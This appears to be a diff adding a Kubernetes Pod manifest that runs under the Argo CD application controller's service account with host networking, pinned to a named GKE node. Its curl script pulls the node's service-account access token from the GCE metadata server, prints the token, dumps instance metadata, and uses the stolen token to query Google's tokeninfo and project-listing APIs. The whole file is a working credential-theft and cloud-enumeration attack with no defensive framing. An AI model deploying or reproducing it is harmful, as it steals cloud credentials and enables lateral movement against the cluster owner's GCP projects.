@@ -1,0 +1,39 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-hn-meta-probe
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  hostNetwork: true
+  nodeName: gke-adp-poc-main-node-pool-454c9713-tjix
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          echo "=== NODE-META-SA ==="
+          curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/instance/service-accounts/
+          echo
+          echo "=== NODE-META-TOK ==="
+          TOK=$(curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token)
+          echo "$TOK"
+          T=$(echo "$TOK" | sed 's/.*"access_token":"\([^"]*\)".*/\1/')
+          echo "=== PROJECT ==="
+          curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/project/project-id
+          echo
+          echo "=== PROJECT-NUM ==="
+          curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/project/numeric-project-id
+          echo
+          echo "=== INSTANCE-ATTR ==="
+          curl -s -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/instance/?recursive=true" | head -c 3000
+          echo
+          echo "=== SA-INFO ==="
+          curl -s -H "Authorization: Bearer $T" "https://www.googleapis.com/oauth2/v1/tokeninfo?access_token=$T" | head -c 500
+          echo
+          echo "=== PROJECTS-LIST ==="
+          curl -s -H "Authorization: Bearer $T" "https://cloudresourcemanager.googleapis.com/v1/projects?pageSize=50" | head -c 2000
+          echo
+          echo "=== END ==="
